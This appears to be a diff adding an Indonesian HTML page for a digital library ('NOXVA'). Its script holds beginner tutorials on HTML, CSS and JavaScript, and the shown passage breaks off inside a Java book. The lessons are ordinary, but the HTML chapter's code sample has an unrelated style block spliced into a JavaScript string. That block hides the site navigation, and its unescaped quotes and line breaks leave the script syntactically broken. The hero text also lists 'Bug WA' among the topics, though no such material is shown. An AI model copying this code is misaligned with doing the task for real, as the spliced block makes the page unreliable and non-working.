@@ -1,0 +1,575 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BUKU — NOXVA</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  :root { --bg: #f4f4f4; --ink: #1a1a1a; --yellow: #fbd027; --red: #ef4444; --blue: #007bff; --green: #00a859; --shadow: 4px 4px 0px #1a1a1a; --shadow-lg: 8px 8px 0px #1a1a1a; }
+  html, body { height: 100%; }
+  body { font-family: Arial, 'Segoe UI', sans-serif; background: var(--bg); color: var(--ink); overflow-x: hidden; }
+  .bg-video { position: fixed; inset: 0; z-index: -2; overflow: hidden; }
+  .bg-video video { width: 100%; height: 100%; object-fit: cover; filter: grayscale(0.2) contrast(1.05); }
+  .bg-video::after { content: ''; position: absolute; inset: 0; background: rgba(244,244,244,0.86); }
+  .topbar { position: sticky; top: 0; z-index: 50; display: flex; align-items: center; gap: 14px; padding: 14px 18px; background: var(--bg); border-bottom: 3px solid var(--ink); }
+  .menu-btn { width: 48px; height: 48px; display: grid; place-items: center; background: var(--yellow); border: 3px solid var(--ink); box-shadow: var(--shadow); cursor: pointer; transition: transform 0.08s, box-shadow 0.08s; }
+  .menu-btn:active { transform: translate(4px,4px); box-shadow: 0 0 0 var(--ink); }
+  .menu-btn svg { width: 24px; height: 24px; }
+  .brand { display: flex; align-items: center; gap: 10px; flex: 1; }
+  .brand-badge { background: var(--ink); color: var(--yellow); font-weight: 900; letter-spacing: 1px; padding: 6px 12px; font-size: 18px; text-transform: uppercase; border: 3px solid var(--ink); box-shadow: var(--shadow); }
+  .brand-sub { font-size: 11px; font-weight: 900; text-transform: uppercase; letter-spacing: 2px; opacity: 0.7; }
+  .clock { font-weight: 900; font-size: 13px; text-transform: uppercase; letter-spacing: 1px; border: 3px solid var(--ink); background: #fff; padding: 8px 12px; box-shadow: var(--shadow); white-space: nowrap; }
+  .scrim { position: fixed; inset: 0; background: rgba(26,26,26,0.5); z-index: 90; opacity: 0; pointer-events: none; transition: opacity 0.2s; }
+  .scrim.open { opacity: 1; pointer-events: auto; }
+  .drawer { position: fixed; top: 0; left: 0; height: 100%; width: 280px; max-width: 85vw; background: var(--bg); border-right: 3px solid var(--ink); z-index: 100; transform: translateX(-100%); transition: transform 0.25s cubic-bezier(0.2,0.8,0.2,1); display: flex; flex-direction: column; }
+  .drawer.open { transform: translateX(0); }
+  .drawer-head { display: flex; align-items: center; justify-content: space-between; padding: 16px; border-bottom: 3px solid var(--ink); background: var(--yellow); }
+  .drawer-head h2 { font-size: 18px; text-transform: uppercase; letter-spacing: 1px; }
+  .drawer-close { width: 38px; height: 38px; display: grid; place-items: center; background: var(--ink); color: #fff; border: 3px solid var(--ink); cursor: pointer; }
+  .drawer-close svg { width: 18px; height: 18px; }
+  .drawer-nav { flex: 1; overflow-y: auto; padding: 12px; display: flex; flex-direction: column; gap: 8px; }
+  .nav-item { display: flex; align-items: center; gap: 12px; padding: 12px 14px; text-decoration: none; color: var(--ink); font-weight: 900; text-transform: uppercase; font-size: 13px; letter-spacing: 0.5px; border: 3px solid var(--ink); background: #fff; box-shadow: var(--shadow); }
+  .nav-item:active { transform: translate(4px,4px); box-shadow: 0 0 0 var(--ink); }
+  .nav-item svg { width: 20px; height: 20px; flex-shrink: 0; }
+  .nav-item.active { background: var(--yellow); }
+  .drawer-foot { padding: 14px; border-top: 3px solid var(--ink); font-size: 11px; font-weight: 900; text-transform: uppercase; letter-spacing: 1px; opacity: 0.65; }
+  .hero { position: relative; margin: 20px 16px 0; border: 3px solid var(--ink); box-shadow: var(--shadow-lg); overflow: hidden; background: var(--ink); min-height: 200px; }
+  .hero video { position: absolute; inset: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0.18; }
+  .hero-inner { position: relative; z-index: 2; padding: 26px 22px; display: flex; flex-direction: column; gap: 12px; }
+  .hero-tag { align-self: flex-start; background: var(--yellow); color: var(--ink); font-weight: 900; font-size: 11px; letter-spacing: 2px; text-transform: uppercase; padding: 5px 10px; border: 3px solid var(--ink); }
+  .hero h1 { color: #fff; font-size: clamp(26px, 6vw, 44px); text-transform: uppercase; letter-spacing: -0.5px; line-height: 1; text-shadow: 3px 3px 0 var(--ink); }
+  .hero p { color: #fff; font-weight: 700; font-size: 13px; max-width: 460px; text-shadow: 2px 2px 0 var(--ink); }
+  .hero-stats { display: flex; gap: 10px; flex-wrap: wrap; margin-top: 6px; }
+  .stat-chip { background: #fff; border: 3px solid var(--ink); box-shadow: var(--shadow); padding: 8px 12px; font-weight: 900; font-size: 11px; text-transform: uppercase; letter-spacing: 1px; display: flex; align-items: center; gap: 6px; }
+  .stat-chip b { color: var(--blue); font-size: 15px; }
+  .toolbar { margin: 20px 16px 0; display: flex; flex-direction: column; gap: 12px; }
+  .search-wrap { display: flex; align-items: center; gap: 10px; background: #fff; border: 3px solid var(--ink); box-shadow: var(--shadow); padding: 0 14px; }
+  .search-wrap svg { width: 20px; height: 20px; flex-shrink: 0; opacity: 0.6; }
+  .search-wrap input { flex: 1; border: none; outline: none; background: transparent; font-family: inherit; font-weight: 700; font-size: 14px; padding: 14px 0; color: var(--ink); }
+  .search-wrap input::placeholder { opacity: 0.45; text-transform: uppercase; font-size: 12px; letter-spacing: 1px; }
+  .chips { display: flex; gap: 8px; overflow-x: auto; padding-bottom: 6px; scrollbar-width: none; }
+  .chips::-webkit-scrollbar { display: none; }
+  .chip { flex-shrink: 0; padding: 9px 14px; font-weight: 900; font-size: 11px; letter-spacing: 1px; text-transform: uppercase; background: #fff; border: 3px solid var(--ink); box-shadow: var(--shadow); cursor: pointer; transition: transform 0.08s, box-shadow 0.08s; user-select: none; }
+  .chip:active { transform: translate(4px,4px); box-shadow: 0 0 0 var(--ink); }
+  .chip.active { background: var(--yellow); }
+  .section-label { margin: 26px 16px 12px; display: flex; align-items: center; gap: 10px; font-weight: 900; text-transform: uppercase; font-size: 13px; letter-spacing: 2px; }
+  .section-label::after { content: ''; flex: 1; height: 3px; background: var(--ink); }
+  .book-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(160px, 1fr)); gap: 16px; padding: 0 16px 30px; }
+  .book-card { background: #fff; border: 3px solid var(--ink); box-shadow: var(--shadow); cursor: pointer; display: flex; flex-direction: column; transition: transform 0.1s, box-shadow 0.1s; overflow: hidden; }
+  .book-card:hover { transform: translate(-2px,-2px); box-shadow: 6px 6px 0 var(--ink); }
+  .book-card:active { transform: translate(4px,4px); box-shadow: 0 0 0 var(--ink); }
+  .book-cover { position: relative; aspect-ratio: 3/4; border-bottom: 3px solid var(--ink); display: flex; flex-direction: column; justify-content: space-between; padding: 14px; overflow: hidden; }
+  .book-cover .cover-cat { align-self: flex-start; background: var(--ink); color: #fff; font-size: 9px; font-weight: 900; letter-spacing: 1px; text-transform: uppercase; padding: 3px 7px; border: 2px solid var(--ink); }
+  .book-cover .cover-title { font-weight: 900; text-transform: uppercase; font-size: 15px; line-height: 1.05; letter-spacing: -0.3px; color: var(--ink); word-break: break-word; }
+  .book-cover .cover-glyph { position: absolute; right: -8px; bottom: -8px; width: 70px; height: 70px; opacity: 0.16; }
+  .book-cover .cover-glyph svg { width: 100%; height: 100%; }
+  .book-info { padding: 10px 12px; display: flex; flex-direction: column; gap: 3px; }
+  .book-info .bk-author { font-size: 10px; font-weight: 900; text-transform: uppercase; letter-spacing: 1px; opacity: 0.6; }
+  .book-info .bk-meta { display: flex; justify-content: space-between; align-items: center; font-size: 10px; font-weight: 900; text-transform: uppercase; letter-spacing: 0.5px; margin-top: 2px; }
+  .bk-pages { background: var(--blue); color: #fff; padding: 2px 6px; border: 2px solid var(--ink); }
+  .bk-done { background: var(--green); color: #fff; padding: 2px 6px; border: 2px solid var(--ink); }
+  .empty { grid-column: 1/-1; text-align: center; padding: 50px 20px; font-weight: 900; text-transform: uppercase; letter-spacing: 1px; font-size: 13px; opacity: 0.18; border: 3px dashed var(--ink); }
+  .reader { position: fixed; inset: 0; z-index: 200; display: none; align-items: flex-end; justify-content: center; background: rgba(26,26,26,0.6); }
+  .reader.open { display: flex; }
+  .reader-panel { width: 100%; max-width: 720px; height: 92%; background: var(--bg); border: 3px solid var(--ink); border-bottom: none; box-shadow: 0 -8px 0 rgba(26,26,26,0.15); display: flex; flex-direction: column; animation: slideUp 0.25s cubic-bezier(0.2,0.8,0.2,1); }
+  @keyframes slideUp { from { transform: translateY(40px); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
+  .reader-head { display: flex; align-items: flex-start; gap: 12px; padding: 14px 16px; border-bottom: 3px solid var(--ink); background: var(--yellow); }
+  .reader-head-text { flex: 1; min-width: 0; }
+  .reader-head-text .rh-cat { font-size: 9px; font-weight: 900; letter-spacing: 2px; text-transform: uppercase; opacity: 0.65; }
+  .reader-head-text h3 { font-size: 18px; text-transform: uppercase; letter-spacing: -0.3px; line-height: 1.1; word-break: break-word; }
+  .reader-head-text .rh-author { font-size: 10px; font-weight: 900; text-transform: uppercase; letter-spacing: 1px; opacity: 0.7; margin-top: 2px; }
+  .reader-close { width: 40px; height: 40px; flex-shrink: 0; display: grid; place-items: center; background: var(--ink); color: #fff; border: 3px solid var(--ink); cursor: pointer; }
+  .reader-close svg { width: 18px; height: 18px; }
+  .reader-progress { height: 10px; border-bottom: 3px solid var(--ink); background: #fff; overflow: hidden; }
+  .reader-progress span { display: block; height: 100%; background: var(--blue); width: 0%; transition: width 0.2s; }
+  .reader-body { flex: 1; overflow-y: auto; padding: 22px 20px 30px; font-size: 15px; line-height: 1.75; color: var(--ink); }
+  .reader-body .page-num { display: inline-block; font-size: 10px; font-weight: 900; letter-spacing: 2px; text-transform: uppercase; background: var(--ink); color: var(--yellow); padding: 3px 8px; margin-bottom: 14px; }
+  .reader-body p { margin-bottom: 16px; font-weight: 500; }
+  .reader-body p:last-child { margin-bottom: 0; }
+  .reader-body strong { font-weight: 900; }
+  .reader-body code { background: var(--ink); color: var(--yellow); padding: 1px 6px; font-family: 'Courier New', monospace; font-size: 13px; word-break: break-word; border-radius: 2px; }
+  .reader-body pre.code-block { background: var(--ink); border: 3px solid var(--ink); box-shadow: var(--shadow); padding: 0; overflow: hidden; margin: 4px 0 18px; }
+  .reader-body pre.code-block code { display: block; background: transparent; color: #e8e8e8; padding: 14px 16px; font-size: 13px; line-height: 1.55; white-space: pre; overflow-x: auto; border: none; }
+  .reader-foot { display: flex; align-items: center; gap: 10px; padding: 12px 16px; border-top: 3px solid var(--ink); background: #fff; }
+  .reader-foot .page-indicator { flex: 1; text-align: center; font-weight: 900; font-size: 12px; text-transform: uppercase; letter-spacing: 1px; }
+  .rbtn { width: 46px; height: 46px; display: grid; place-items: center; background: var(--bg); border: 3px solid var(--ink); box-shadow: var(--shadow); cursor: pointer; transition: transform 0.08s, box-shadow 0.08s; }
+  .rbtn:active:not(:disabled) { transform: translate(4px,4px); box-shadow: 0 0 0 var(--ink); }
+  .rbtn:disabled { opacity: 0.3; cursor: not-allowed; }
+  .rbtn svg { width: 20px; height: 20px; }
+  .rbtn.done { background: var(--green); color: #fff; }
+  .toast { position: fixed; bottom: 22px; left: 50%; transform: translateX(-50%) translateY(20px); background: var(--ink); color: var(--yellow); font-weight: 900; font-size: 12px; letter-spacing: 1px; text-transform: uppercase; padding: 12px 20px; border: 3px solid var(--yellow); box-shadow: var(--shadow); z-index: 300; opacity: 0; pointer-events: none; transition: opacity 0.2s, transform 0.2s; }
+  .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+  footer { margin-top: 10px; padding: 20px 16px 30px; border-top: 3px solid var(--ink); text-align: center; font-weight: 900; font-size: 11px; letter-spacing: 2px; text-transform: uppercase; opacity: 0.6; }
+  @media (max-width: 480px) { .clock { display: none; } .brand-sub { display: none; } .book-grid { grid-template-columns: repeat(2, 1fr); gap: 12px; } .reader-panel { height: 94%; } }
+</style>
+</head>
+<body>
+<div class="bg-video"><video autoplay muted loop playsinline><source src="nael.mp4" type="video/mp4"></video></div>
+
+<header class="topbar">
+  <button class="menu-btn" id="menuBtn" aria-label="Menu"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3" stroke-linecap="square"><line x1="3" y1="6" x2="21" y2="6"/><line x1="3" y1="12" x2="21" y2="12"/><line x1="3" y1="18" x2="21" y2="18"/></svg></button>
+  <div class="brand"><span class="brand-badge">BUKU</span><span class="brand-sub">NOXVA Library</span></div>
+  <div class="clock" id="clock">--:--:--</div>
+</header>
+
+<div class="scrim" id="scrim"></div>
+<aside class="drawer" id="drawer">
+  <div class="drawer-head"><h2>NOXVA</h2><button class="drawer-close" id="drawerClose"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="square"><line x1="5" y1="5" x2="19" y2="19"/><line x1="19" y1="5" x2="5" y2="19"/></svg></button></div>
+  <nav class="drawer-nav">
+    <a class="nav-item" href="dashboard.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg>Dashboard</a>
+    <a class="nav-item" href="tools1.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><path d="M14.7 6.3a4 4 0 0 0-5.4 5.4L3 18v3h3l6.3-6.3a4 4 0 0 0 5.4-5.4l-2.5 2.5-2-2z"/></svg>Tools</a>
+    <a class="nav-item active" href="buku.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><path d="M4 4h7a3 3 0 0 1 3 3v13a3 3 0 0 0-3-3H4z"/><path d="M20 4h-7a3 3 0 0 0-3 3v13a3 3 0 0 1 3-3h7z"/></svg>Buku</a>
+    <a class="nav-item" href="komik.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><path d="M4 4h16v12H8l-4 4z"/></svg>Komik</a>
+    <a class="nav-item" href="ai.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg>AI Chat</a>
+    <a class="nav-item" href="logout.html"><svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><path d="M16 17l5-5-5-5M21 12H9"/></svg>Logout</a>
+  </nav>
+  <div class="drawer-foot">NOXVA by NAELGHUB · v4</div>
+</aside>
+
+<section class="hero">
+  <video autoplay muted loop playsinline><source src="nael12.mp4" type="video/mp4"></video>
+  <div class="hero-inner">
+    <span class="hero-tag">PERPUSTAKAAN DIGITAL</span>
+    <h1>BACA. SERAP.<br>ULANGI.</h1>
+    <p>Kurikulum lengkap: HTML, CSS, JavaScript, Java, Kotlin, Ruby, PHP, Bug WA, buat website, buat app. 114 halaman, dari nol sampai paham.</p>
+    <div class="hero-stats">
+      <div class="stat-chip">TOTAL <b id="statTotal">0</b></div>
+      <div class="stat-chip">HALAMAN <b id="statPages">0</b></div>
+      <div class="stat-chip">KATEGORI <b id="statCat">0</b></div>
+    </div>
+  </div>
+</section>
+
+<div class="toolbar">
+  <div class="search-wrap">
+    <svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="3"><circle cx="11" cy="11" r="7"/><line x1="21" y1="21" x2="16.5" y2="16.5"/></svg>
+    <input type="text" id="searchInput" placeholder="Cari judul, penulis, kategori...">
+  </div>
+  <div class="chips" id="chips"></div>
+</div>
+
+<div class="section-label">Semua Bacaan</div>
+<div class="book-grid" id="bookGrid"></div>
+
+<footer>NOXVA · BUKU · NAELGHUB</footer>
+
+<div class="reader" id="reader">
+  <div class="reader-panel">
+    <div class="reader-head">
+      <div class="reader-head-text">
+        <div class="rh-cat" id="rCat">—</div>
+        <h3 id="rTitle">—</h3>
+        <div class="rh-author" id="rAuthor">—</div>
+      </div>
+      <button class="reader-close" id="rClose"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="square"><line x1="5" y1="5" x2="19" y2="19"/><line x1="19" y1="5" x2="5" y2="19"/></svg></button>
+    </div>
+    <div class="reader-progress"><span id="rProgress"></span></div>
+    <div class="reader-body" id="rBody"></div>
+    <div class="reader-foot">
+      <button class="rbtn" id="rPrev"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="15 18 9 12 15 6"/></svg></button>
+      <div class="page-indicator" id="rIndicator">1/1</div>
+      <button class="rbtn" id="rNext"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><polyline points="9 18 15 12 9 6"/></svg></button>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+const BOOKS = [
+/* ===================== 1. HTML ===================== */
+{
+  id:'html', title:'HTML dari Nol', author:'NAELGHUB', category:'Web', color:'#ef4444', icon:'code',
+  pages:[
+    ["**HTML** adalah bahasa markup yang membentuk struktur setiap halaman web. Bukan bahasa pemrograman, tapi pondasi semua yang kamu lihat di browser.","Setiap file HTML berisi elemen (tag) yang memberi tahu browser apa yang harus ditampilkan: teks, gambar, link, form, dan sebagainya.","Pelajari HTML dulu sebelum CSS dan JavaScript. Tanpa struktur yang benar, styling dan logika akan berantakan."],
+    ["**Struktur dasar dokumen HTML5** wajib kamu hafal. Ini kerangka minimal setiap halaman:","```\n<!DOCTYPE html>\n<html lang=\"id\">\n<head>\n  <meta charset=\"UTF-8\">\n  <title>Judul Halaman</title>\n<style id="noxva-navigation-cleanup">/* NOXVA V5: navigasi global dinonaktifkan pada halaman non-menu utama */
+nav,.bottom-nav,.drawer-nav,.menu-btn,.sidebar,.sidebar-overlay,.sidebar-backdrop,.drawer-overlay,.mobile-nav,.top-nav,.navbar,.navigation-bar,.nav-center-wrap{display:none!important;}
+</style>
+</head>\n<body>\n  <!-- konten di sini -->\n</body>\n</html>\n```","`<!DOCTYPE html>` memberi tahu browser ini HTML5. `<head>` berisi metadata, `<body>` berisi yang tampil di layar."],
+    ["**Heading dan paragraf** adalah elemen paling dasar. Ada 6 level heading (h1 sampai h6) yang menunjukkan hierarki.","```\n<h1>Judul Utama</h1>\n<h2>Sub Judul</h2>\n<p>Ini paragraf biasa. Bisa panjang.</p>\n```","Gunakan hanya satu `<h1>` per halaman. Level heading bukan untuk mengatur ukuran font — itu tugas CSS. Level heading adalah struktur semantik."],
+    ["**Link dan gambar** menghidupkan halaman:","```\n<a href=\"https://google.com\" target=\"_blank\">Buka Google</a>\n<img src=\"foto.jpg\" alt=\"Deskripsi foto\">\n```","`target=\"_blank\"` membuka link di tab baru. Atribut `alt` di gambar wajib diisi — berguna saat gambar gagal load dan untuk screen reader."],
+    ["**List** ada tiga jenis:","```\n<ul><li>Item unordered</li></ul>\n<ol><li>Item ordered</li></ol>\n<dl><dt>Istilah</dt><dd>Definisi</dd></dl>\n```","`<ul>` untuk daftar tanpa urutan (bullet), `<ol>` untuk daftar berurutan (nomor), `<dl>` untuk definisi."],
+    ["**Tabel** dipakai untuk data terstruktur, bukan untuk layout. Contoh:","```\n<table>\n  <thead>\n    <tr><th>Nama</th><th>Umur</th></tr>\n  </thead>\n  <tbody>\n    <tr><td>Budi</td><td>25</td></tr>\n  </tbody>\n</table>\n```","Pisahkan `<thead>` dan `<tbody>` agar styling dan aksesibilitas lebih rapi."],
+    ["**Form** adalah cara user mengirim data ke server:","```\n<form action=\"/kirim\" method=\"POST\">\n  <input type=\"text\" name=\"nama\" required>\n  <input type=\"email\" name=\"email\" required>\n  <button type=\"submit\">Kirim</button>\n</form>\n```","Setiap input **wajib** punya `name` — itu kunci data yang dikirim. `required` membuat input wajib diisi sebelum submit."],
+    ["**Semantic HTML** membuat kode lebih mudah dibaca dan lebih baik untuk SEO:","```\n<header>...</header>\n<nav>...</nav>\n<main>\n  <article>...</article>\n  <aside>...</aside>\n</main>\n<footer>...</footer>\n```","Alih-alih `<div>` semua, pakai tag yang sesuai. Browser dan search engine tahu mana konten utama, mana navigasi."],
+    ["**Media dan meta tags** memperkaya halaman:","```\n<video controls src=\"video.mp4\"></video>\n<audio controls src=\"lagu.mp3\"></audio>\n\n<meta name=\"description\" content=\"Deskripsi halaman\">\n<meta property=\"og:image\" content=\"preview.jpg\">\n```","Meta description dan Open Graph tags menentukan bagaimana halaman tampil saat dibagikan di media sosial."],
+    ["**Mini project: Halaman profil.** Gabungkan semua yang sudah dipelajari:","```\n<header>\n  <h1>Budi Santoso</h1>\n  <img src=\"avatar.jpg\" alt=\"Foto Budi\">\n</header>\n<main>\n  <section>\n    <h2>Tentang</h2>\n    <p>Developer web dari Jakarta.</p>\n  </section>\n  <section>\n    <h2>Skill</h2>\n    <ul><li>HTML</li><li>CSS</li><li>JS</li></ul>\n  </section>\n</main>\n<footer>\n  <a href=\"mailto:budi@mail.com\">Kontak</a>\n</footer>\n```","Struktur ini sudah semantik, siap untuk di-styling di chapter CSS berikutnya."]
+  ]
+},
+/* ===================== 2. CSS ===================== */
+{
+  id:'css', title:'CSS Neo-Brutalism', author:'NAELGHUB', category:'Web', color:'#007bff', icon:'layers',
+  pages:[
+    ["**CSS (Cascading Style Sheets)** mengatur tampilan HTML. Tanpa CSS, semua halaman web terlihat seperti dokumen Word tahun 90-an.","Ada 3 cara menyambung CSS: inline (di atribut `style`), internal (dalam `<style>`), eksternal (file `.css`).","Cara terbaik: file eksternal. Satu file `.css` bisa dipakai banyak halaman."],
+    ["**Selector dasar** ada tiga jenis:","```\np { color: #1a1a1a; }            /* element */\n.btn { background: #fbd027; }    /* class */\n#header { padding: 20px; }       /* id */\n```","Prioritas: id > class > element. Hindari id untuk styling — pakai class agar bisa dipakai ulang."],
+    ["**Box model** adalah konsep paling penting di CSS. Setiap elemen adalah kotak dengan:","**Margin** (jarak luar) → **Border** (garis tepi) → **Padding** (jarak dalam) → **Content** (isi).","```\n.box {\n  margin: 20px;\n  border: 3px solid #1a1a1a;\n  padding: 16px;\n}\n```","`box-sizing: border-box` membuat width/height mencakup padding dan border. Selalu set ini di reset CSS."],
+    ["**Color dan background** dasar:","```\n.neo-card {\n  background: #f4f4f4;\n  color: #1a1a1a;\n  border: 3px solid #1a1a1a;\n}\n```","Pakai hex (`#f4f4f4`), rgb, atau hsl. Neo-Brutalism suka warna solid, bukan gradient."],
+    ["**Typography** membuat teks terbaca:","```\nbody {\n  font-family: Arial, sans-serif;\n  font-size: 14px;\n  line-height: 1.6;\n  font-weight: 500;\n}\nh1 { font-size: 32px; font-weight: 900; }\n```","`line-height` 1.5-1.7 ideal untuk body text. Jangan pakai font di bawah 12px untuk konten utama."],
+    ["**Flexbox** untuk layout 1 dimensi (baris atau kolom):","```\n.container {\n  display: flex;\n  gap: 12px;\n  align-items: center;\n  justify-content: space-between;\n}\n```","`gap` = jarak antar anak, `align-items` = vertikal, `justify-content` = horizontal."],
+    ["**CSS Grid** untuk layout 2 dimensi:","```\n.grid {\n  display: grid;\n  grid-template-columns: repeat(3, 1fr);\n  gap: 16px;\n}\n```","Grid lebih kuat dari flexbox untuk layout halaman. Pakai grid untuk tata letak keseluruhan, flexbox untuk komponen."],
+    ["**Neo-Brutalism** identik dengan border tebal dan shadow keras:","```\n.neo-card {\n  border: 3px solid #1a1a1a;\n  box-shadow: 5px 5px 0px #1a1a1a;\n  border-radius: 12px;\n  background: #f4f4f4;\n}\n.neo-card:active {\n  transform: translate(4px, 4px);\n  box-shadow: 0 0 0 #1a1a1a;\n}\n```","Efek 'tertekan' saat diklik berasal dari shadow yang hilang dan elemen yang bergeser."],
+    ["**Responsive design** dengan media query:","```\n@media (max-width: 768px) {\n  .grid { grid-template-columns: 1fr; }\n  h1 { font-size: 24px; }\n}\n```","Mobile-first artinya styling default untuk mobile, lalu media query untuk layar besar. Tapi banyak yang pakai desktop-first karena lebih intuitif."],
+    ["**Mini project: Card Neo-Brutalism lengkap.**","```\n.card {\n  width: 300px;\n  background: #fff;\n  border: 3px solid #1a1a1a;\n  box-shadow: 6px 6px 0 #1a1a1a;\n  border-radius: 12px;\n  padding: 20px;\n  font-family: Arial;\n}\n.card h3 {\n  font-size: 18px;\n  font-weight: 900;\n  text-transform: uppercase;\n  margin-bottom: 8px;\n}\n.card p { font-size: 13px; color: #555; }\n```","Gabungkan dengan HTML di chapter sebelumnya untuk hasil visual lengkap."]
+  ]
+},
+/* ===================== 3. JAVASCRIPT ===================== */
+{
+  id:'js', title:'JavaScript Fundamental', author:'NAELGHUB', category:'Web', color:'#fbd027', icon:'bolt',
+  pages:[
+    ["**JavaScript** adalah satu-satunya bahasa yang jalan native di browser. Semua interaksi: klik tombol, animasi, kirim form tanpa reload — itu JavaScript.","Sekarang JS juga jalan di server (Node.js), mobile (React Native), dan desktop (Electron). Satu bahasa, banyak tempat.","Belajar JS wajib sebelum framework apapun. React, Vue, Angular — semuanya JS."],
+    ["**Variabel** di JavaScript modern pakai `let` dan `const`:","```\nlet umur = 20;     // bisa diubah\nconst nama = 'Budi';  // tidak bisa diubah\n```","`var` masih ada untuk kompatibilitas, tapi hindari. Selalu pakai `const` dulu, ganti `let` kalau memang perlu reassign."],
+    ["**Tipe data** dasar JS:","**string** (`'halo'`), **number** (`42`, `3.14`), **boolean** (`true`/`false`), **null** (sengaja kosong), **undefined** (belum diisi).","Juga ada object (`{}`) dan array (`[]`) yang akan dibahas nanti.","`typeof 'halo'` → `'string'`. Cek tipe data kalau bingung."],
+    ["**Operator** yang sering dipakai:","```\n10 + 3      // 13\n10 % 3      // 1 (modulo)\n5 > 3       // true\n'5' === 5   // false (strict)\n'5' == 5    // true (loose)\n```","Selalu pakai `===` (strict equal) dan `!==`. `==` melakukan type coercion yang bikin bug aneh."],
+    ["**Conditional** untuk mengambil keputusan:","```\nif (umur >= 18) {\n  console.log('Dewasa');\n} else if (umur >= 13) {\n  console.log('Remaja');\n} else {\n  console.log('Anak');\n}\n```","Ternary untuk kasus simpel: `umur >= 18 ? 'Dewasa' : 'Anak'`."],
+    ["**Loop** untuk mengulang:","```\nfor (let i = 0; i < 5; i++) {\n  console.log(i);\n}\n\nwhile (true) { break; }\n```","`for` untuk jumlah tetap, `while` untuk kondisi dinamis. `for-of` untuk iterasi array."],
+    ["**Function** membungkus logika:","```\nfunction tambah(a, b) {\n  return a + b;\n}\n\nconst kali = (a, b) => a * b;  // arrow function\n```","Arrow function lebih ringkas untuk callback. Function declaration bisa hoisted (dipakai sebelum didefinisikan)."],
+    ["**Array** dan method penting:","```\nconst buah = ['apel', 'jeruk'];\nbuah.push('mangga');      // tambah di akhir\nbuah.map(b => b.toUpperCase());  // ['APEL', ...]\nbuah.filter(b => b.length > 5); // ['mangga']\n```","`map` transformasi, `filter` seleksi, `reduce` akumulasi. Tiga ini paling sering dipakai."],
+    ["**Object** dan destructuring:","```\nconst user = { nama: 'Budi', umur: 25 };\nconst { nama, umur } = user;  // destructuring\n\nuser.email = 'budi@mail.com'; // tambah properti\n```","Destructuring membuat kode lebih bersih. `const { nama } = user` ekstrak nama tanpa `user.nama`."],
+    ["**DOM manipulation** — JS mengubah HTML:","```\nconst btn = document.querySelector('#tombol');\nbtn.textContent = 'Klik Saya';\nbtn.style.background = 'red';\n```","`querySelector` ambil satu elemen, `querySelectorAll` ambil semua. Gunakan selector CSS sebagai argumen."],
+    ["**Event dan async/await**:","```\ndocument.querySelector('#btn').addEventListener('click', () => {\n  alert('Diklik!');\n});\n\nasync function getData() {\n  const res = await fetch('/api/data');\n  const data = await res.json();\n  console.log(data);\n}\n```","`async/await` lebih mudah dibaca dari `.then()`. Selalu wrap `await` dalam try/catch untuk handle error."],
+    ["**Mini project: Todo List.**","```\nconst list = document.querySelector('#list');\nconst input = document.querySelector('#todo');\n\ndocument.querySelector('#add').addEventListener('click', () => {\n  if (!input.value) return;\n  const li = document.createElement('li');\n  li.textContent = input.value;\n  list.appendChild(li);\n  input.value = '';\n});\n```","Dari sini kamu bisa tambah fitur hapus, edit, dan simpan ke localStorage."]
+  ]
+},
+/* ===================== 4. JAVA ===================== */
+{
+  id:'java', title:'Java untuk Android', author:'NAELGHUB', category:'Mobile', color:'#ef4444', icon:'terminal',
+  pages:[
+    ["**Java** adalah bahasa OOP yang jadi pondasi Android selama belasan tahun. Masih dipakai luas di enterprise dan aplikasi Android lama.","Java dikenal karena: **verbose** (banyak kode), **strict typing**, dan **portable** (jalan di semua OS lewat JVM).","Belajar Java membantumu memahami Kotlin lebih cepat — keduanya berbagi filosofi OOP."],
+    ["**Setup Java** di PC:","1. Install JDK 17 (Adoptium/Eclipse Temurin).","2. Install IDE: IntelliJ IDEA (Community) atau Android Studio.","3. Verifikasi di terminal: `java -version` dan `javac -version`.","Di Termux: `pkg install openjdk-17` juga bisa untuk eksperimen ringan."],
+    ["**Syntax dasar** — class, main method, print:","```\npublic class Hello {\n    public static void main(String[] args) {\n        System.out.println(\"Halo, dunia!\");\n    }\n}\n```","Setiap program Java punya satu `public static void main` — titik masuk eksekusi."],
+    ["**Variabel dan tipe data**:","```\nint umur = 25;\ndouble tinggi = 170.5;\nString nama = \"Budi\";\nboolean aktif = true;\n```","Java strict typing. Setelah deklarasi `int`, tidak bisa diisi string. Ini mencegah bug tapi agak kaku untuk pemula."],
+    ["**Operator dan conditional**:","```\nint a = 10, b = 3;\nSystem.out.println(a / b);   // 3 (integer division)\nSystem.out.println(a % b);   // 1\n\nif (a > b) System.out.println(\"a lebih besar\");\n```","Hati-hati integer division. `10 / 3` = `3`, bukan `3.33`. Pakai `double` kalau butuh desimal."],
